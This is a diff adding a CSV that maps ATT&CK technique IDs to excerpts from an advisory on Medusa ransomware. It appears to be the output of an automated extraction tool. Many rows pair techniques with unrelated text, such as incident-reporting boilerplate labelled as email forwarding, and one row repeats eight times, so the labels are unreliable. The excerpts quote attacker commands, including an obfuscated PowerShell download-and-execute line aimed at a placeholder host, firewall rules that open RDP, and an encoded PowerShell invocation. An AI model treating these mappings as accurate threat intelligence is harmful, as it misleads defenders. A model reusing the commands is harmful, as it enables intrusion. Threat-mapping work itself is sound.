@@ -1,0 +1,77 @@
+technique_id,technique_name,evidence,chunk,valid_id,evidence_found
+T1596,Search Open Technical Databases,"Medusa actors’ operations, including more specifics about their affiliate model and payment ranges for initial access brokers",0,True,True
+T1114.003,Email Forwarding Rule,"When available, please include the following information regarding the incident: date, time, and location of the incident; type of activity; number of people affected; type of equipment used for the activity; the name of the submitting company or organization; and a designated point of contact.",0,True,True
+T1025,Data from Removable Media,exploited vulnerabilities,0,True,True
+T1114,Email Collection,"When available, please include the following information regarding the incident: date, time, and location of the incident; type of activity; number of people affected; type of equipment used for the activity; the name of the submitting company or organization; and a designated point of contact.",0,True,True
+T1659,Content Injection,use of Interactsh URLs for exploit verification,0,True,True
+T1650,Acquire Access,"Medusa actors’ operations, including more specifics about their affiliate model and payment ranges for initial access brokers",0,True,True
+T1597.002,Purchase Technical Data,payment ranges for initial access brokers,0,True,True
+T1590.006,Network Security Appliances,"also lists additional tools for network enumeration, persistence, and stealth, including detailed PowerShell obfuscation techniques and command-and-control utilities.",1,True,True
+T1090,Proxy,"also lists additional tools for network enumeration, persistence, and stealth, including detailed PowerShell obfuscation techniques and command-and-control utilities.",1,True,True
+T1587.001,Malware,Medusa is a ransomware-as-a-service (RaaS) variant first identified in June 2021.,2,True,True
+T1518.002,Backup Software Discovery,"As of April 2026, Medusa developers and affiliates—referred to as “Medusa actors” in this advisory—have impacted over 500 victims from a variety of critical infrastructure sectors.",2,True,True
+T1518,Software Discovery,"As of April 2026, Medusa developers and affiliates—referred to as “Medusa actors” in this advisory—have impacted over 500 victims from a variety of critical infrastructure sectors.",2,True,True
+T1176.002,IDE Extensions,"Note: This advisory was originally published March 12, 2025, to share TTPs and IOCs of Medusa ransomware as of February 2025.",2,True,True
+T1564.014,Extended Attributes,"Note: This advisory was originally published March 12, 2025, to share TTPs and IOCs of Medusa ransomware as of February 2025.",2,True,True
+T1218.005,Mshta,"Note: This advisory was originally published March 12, 2025, to share TTPs and IOCs of Medusa ransomware as of February 2025.",2,True,True
+T1490,Inhibit System Recovery,"Note: This advisory was originally published March 12, 2025, to share TTPs and IOCs of Medusa ransomware as of February 2025.",2,True,True
+T1650.001,Initial Access: Spearphishing Link,Phishing campaigns as a primary method for stealing victim credentials,3,False,True
+T1587.004,Exploits: Use of Publicly Known Exploits,Exploitation of unpatched software vulnerabilities through Common Vulnerabilities and Exposures (CVEs) such as: o ScreenConnect vulnerability CVE-2024-1709 [CWE-288: Authentication Bypass Using an Alternate Path or Channel]. o Fortinet EMS SQL injection vulnerability CVE-2023-48788 [CWE 89: SQL,3,True,True
+T1587.001,Exploits: Use of Publicly Known Exploits,Exploitation of unpatched software vulnerabilities through Common Vulnerabilities and Exposures (CVEs) such as: o ScreenConnect vulnerability CVE-2024-1709 [CWE-288: Authentication Bypass Using an Alternate Path or Channel]. o Fortinet EMS SQL injection vulnerability CVE-2023-48788 [CWE 89: SQL,3,True,True
+T1588.001,Malware: Malware,Medusa actors use a double-extortion model where they encrypt victim data and threaten to publicly release exfiltrated data if a ransom is not paid.,3,True,True
+T1218.005,Exploitation for Client Execution: Mshta,"Medusa actors leverage newly announced exploits within vulnerability announcements, such as the February 2026 publication of BeyondTrust vulnerability CVE- 2026-1731, to identify CVEs to exploit.",3,True,False
+T1587.004,Exploits,"However, there is no indication Medusa actors develop their own zero-day or N-day vulnerabilities, preferring instead to obtain advanced access to exploits from unknown sources or to quickly leverage newly announced exploits before potential victims can mitigate vulnerabilities through patching.",4,True,True
+T1190,Exploit Public-Facing Application,24 hours and have been observed to use exploits up to a week before public vulnerability disclosure.,4,True,True
+T1057,Process Discovery,"Medusa actors use living off the land (LOTL) techniques and legitimate tools, such as Advanced IP Scanner and SoftPerfect Network Scanner for initial user, system, and network enumeration.",4,True,True
+T1595.002,Vulnerability Scanning,"Medusa actors use living off the land (LOTL) techniques and legitimate tools, such as Advanced IP Scanner and SoftPerfect Network Scanner for initial user, system, and network enumeration.",4,True,True
+T1499.004,Application or System Exploitation,Medusa actors exploit legitimate tools and use LOTL techniques to avoid detection.,4,True,True
+T1584.004,Server,"Medusa actors make use of Interactsh dynamic URLs to verify successful exploitation. Specifically, actors send HTTP requests to one of the Interactsh domains—oast[.]site, oast[.]pro, or oast[.]fun—embedding subdomain data that identifies the compromised host.",4,True,True
+T1592.004,Client Configurations,Medusa actors use Windows Management Instrumentation (WMI) for querying system information.,4,True,True
+T1659,Content Injection,"Medusa actors use Certutil (certutil.exe), an administrator utility used to manage public key infrastructure (PKI) and download files, is used to avoid detection when performing file ingress.",4,True,False
+T1608.004,Drive-by Target,Medusa actors use several different PowerShell stealth techniques with increasing complexity; these are provided below.,4,True,True
+T1059.001,PowerShell,"In this example, Medusa actors use a well-known stealth technique that executes a base64 encrypted command using specific execution settings.  powershell -exec bypass -enc <base64 encrypted command string>",5,True,True
+T1027.010,Command Obfuscation,"In another example, the DownloadFile string is obfuscated by slicing it into pieces and referencing it via a variable .  powershell -nop -c $x = 'D' + 'Own' + 'LOa' + 'DfI' + 'le'; Invoke-Expression (New-Object Net.WebClient).$x.Invoke(http://<ip>/<RAS tool>.msi)",5,True,False
+T1027.013,Encrypted/Encoded File,The base64 payload is split using empty strings and concatenation and uses a format operator (-f) followed by three arguments to specify character replacements in the base64 payload.,5,True,True
+T1027.009,Embedded Payloads,"The obfuscated base64 PowerShell payload is identical to powerfun.ps1, a publicly available stager script that can create either a reverse or bind shell over Transport Layer Security (TLS) to load additional modules.",5,True,True
+T1027.013,Encrypted/Encoded File,The base64 payload is split using empty strings and concatenation and uses a format operator (-f) followed by three arguments to specify character replacements in the base64 payload.,5,True,True
+T1027,Obfuscated Files or Information,"The obfuscated base64 PowerShell payload is identical to powerfun.ps1, a publicly available stager script that can create either a reverse or bind shell over Transport Layer Security (TLS) to load additional modules.",5,True,True
+T1140,Deobfuscate/Decode Files or Information,The base64 payload is split using empty strings and concatenation and uses a format operator (-f) followed by three arguments to specify character replacements in the base64 payload.,5,True,True
+T1001,Data Obfuscation,"In another example, the DownloadFile string is obfuscated by slicing it into pieces and referencing it via a variable .  powershell -nop -c $x = 'D' + 'Own' + 'LOa' + 'DfI' + 'le'; Invoke-Expression (New-Object Net.WebClient).$x.Invoke(http://<ip>/<RAS tool>.msi)",5,True,False
+T1027,Obfuscated Files or Information,"The obfuscated base64 PowerShell payload is identical to powerfun.ps1, a publicly available stager script that can create either a reverse or bind shell over Transport Layer Security (TLS) to load additional modules.",5,True,True
+T1027.013,Encrypted/Encoded File,The base64 payload is split using empty strings and concatenation and uses a format operator (-f) followed by three arguments to specify character replacements in the base64 payload.,5,True,True
+T1021.004,SSH,"When provided with valid username and password credentials, Medusa actors use PsExec to:  Copy (-c) one script from various batch scripts on the current machine to the remote machine and execute it with system-level privileges (-s).  Execute an already existing local file on a remote machine with ",6,True,True
+T1059.001,PowerShell,"Medusa actors use Mimikatz, the Windows Task Manager, and comsvcs.dll for LSASS dumping to harvest credentials and aid lateral movement.",7,True,True
+T1546.007,Netsh Helper DLL,"openrdp.bat, which first creates a new firewall rule to allow inbound TCP traffic on port 3389:  netsh advfirewall firewall add rule name=",7,True,True
+T1021.006,Windows Remote Management,"Then, a rule to allow remote WMI connections is created:  netsh advfirewall firewall set rule group=",7,True,True
+T1037.004,RC Scripts,"openrdp.bat, which first creates a new firewall rule to allow inbound TCP traffic on port 3389:  netsh advfirewall firewall add rule name=",7,True,True
+T1039,Data from Network Shared Drive,"The actors then copy ntds.dit, system, and security registry hives out of the shadow copy and delete the shadow copy to prevent discovery",7,True,True
+T1558.003,Kerberoasting,"The actors can use the stolen files to create forged Kerberos tickets , effectively compromising the entire domain",7,True,False
+T1003.006,DCSync,"The actors can use the stolen files to create forged Kerberos tickets , effectively compromising the entire domain",7,True,False
+T1202,Indirect Command Execution,"The actors used CrackMapExec (aka NetExec, aka NXC) to enumerate hosts on the network",7,True,True
+T1686.003,Windows Host Firewall,"openrdp.bat, which first creates a new firewall rule to allow inbound TCP traffic on port 3389:  netsh advfirewall firewall add rule name=",7,True,True
+T1039,Data from Network Shared Drive,"The actors then copy ntds.dit, system, and security registry hives out of the shadow copy and delete the shadow copy to prevent discovery",7,True,True
+T1037.004,RC Scripts,"openrdp.bat, which first creates a new firewall rule to allow inbound TCP traffic on port 3389:  netsh advfirewall firewall add rule name=",7,True,True
+T1059.003,Windows Command Shell,"openrdp.bat, which first creates a new firewall rule to allow inbound TCP traffic on port 3389:  netsh advfirewall firewall add rule name=",7,True,True
+T1025,Data from Removable Media,Medusa actors install and use Bandizip to create archives of exfiltration files and Rclone to facilitate exfiltration of data to the Medusa C2 servers.,8,True,False
+T1027,Obfuscated Files or Information,"Medusa actors obfuscate rclone.exe and associated rclone.conf files by renaming the files (for example, to lsp.exe and ngconf.txt).",8,True,True
+T1020,Automated Exfiltration,"Medusa actors exfiltrate small batches of files—for example, credential files or registry hives—using rdpclip.exe, RDP’s built-in file transfer mechanism.",8,True,True
+T1070.004,File Deletion,"The process gaze.exe terminates all services related to backups, security, databases, communication, file sharing, and websites, and then deletes shadow copies and encrypts files with AES-256 before dropping the ransom note.",8,True,True
+T1020,Automated Exfiltration,"Next, the actors remotely turn off virtual machines, encrypt them, and delete their previously installed tools.",8,True,False
+T1020,Automated Exfiltration,"Next, the actors remotely turn off virtual machines, encrypt them, and delete their previously installed tools.",8,True,False
+T1020,Automated Exfiltration,"Next, the actors remotely turn off virtual machines, encrypt them, and delete their previously installed tools.",8,True,False
+T1020,Automated Exfiltration,"Next, the actors remotely turn off virtual machines, encrypt them, and delete their previously installed tools.",8,True,False
+T1020,Automated Exfiltration,"Next, the actors remotely turn off virtual machines, encrypt them, and delete their previously installed tools.",8,True,False
+T1020,Automated Exfiltration,"Next, the actors remotely turn off virtual machines, encrypt them, and delete their previously installed tools.",8,True,False
+T1020,Automated Exfiltration,"Next, the actors remotely turn off virtual machines, encrypt them, and delete their previously installed tools.",8,True,False
+T1020,Automated Exfiltration,"Next, the actors remotely turn off virtual machines, encrypt them, and delete their previously installed tools.",8,True,False
+T1592,Gather Victim Host Information,Medusa actors research victim financial details,9,True,True
+T1597.002,Purchase Technical Data,Medusa actors concurrently advertise sale of the data to interested parties,9,True,False
+T1102.001,Dead Drop Resolver,Medusa actors post ransom demands on the leak site with direct hyperlinks to Medusa-affiliated cryptocurrency wallets,9,True,True
+T1608.001,Upload Malware,Medusa actors operate a .onion data leak site divulging victims alongside countdowns to the release of information,9,True,False
+T1650,Acquire Access,Medusa actors contact victims directly by phone or email,9,True,True
+T1090.002,External Proxy,ExpressVPN,10,True,True
+T1090,Proxy,Mullvad VPN,10,True,True
+T1048,Exfiltration Over Alternative Protocol,http//45.61.150[.]9 4:8000/storm[.]exe URL,10,True,True
+T1011,Exfiltration Over Other Network Medium,IP used to access BeyondTrust session,10,True,True
+T1567.001,Exfiltration to Code Repository,IP associated with SimpleHelp session,10,True,True
+T1127,Trusted Developer Utilities Proxy Execution,SimpleHelp agent was downloaded to victim using this IP,10,True,True
